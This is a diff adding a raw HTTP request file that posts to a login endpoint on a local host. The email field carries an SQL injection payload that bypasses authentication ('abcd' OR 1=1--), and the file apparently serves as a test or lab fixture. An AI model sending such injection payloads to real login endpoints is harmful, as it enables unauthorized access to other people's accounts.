@@ -1,0 +1,11 @@
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:42000
+Content-Type: application/json
+Accept: application/json
+Origin: http://127.0.0.1:42000
+Referer: http://127.0.0.1:42000/
+
+{
+  "email": "'abcd' OR 1=1--",
+  "password": "1234"
+}
